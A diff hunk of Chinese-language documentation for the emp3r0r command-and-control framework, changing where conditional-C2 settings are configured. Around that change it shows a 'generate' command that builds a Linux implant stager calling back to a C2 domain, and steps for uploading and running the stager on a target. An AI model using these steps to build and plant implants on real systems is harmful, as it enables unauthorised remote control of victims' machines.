@@ -47,7 +47,7 @@ stager 通过 emp3r0r 控制台中的 `stager` 模块进行配置。
     ```bash
     generate --type linux_executable --arch amd64 --cc your.domain.com
     ```
-    可选：在 `emp3r0r.json` 里配置 `PreflightURL`、`PreflightIntervalMin`、`PreflightIntervalMax` 以启用条件 C2。
+    可选：在 `build config` 里配置 `PreflightURL`、`PreflightIntervalMin`、`PreflightIntervalMax` 以启用条件 C2。
 3.  **部署**：上传 `stager.so`（推荐）或 `stager` 到目标。
 4.  **执行**：
     - **共享对象 (`.so`)**：
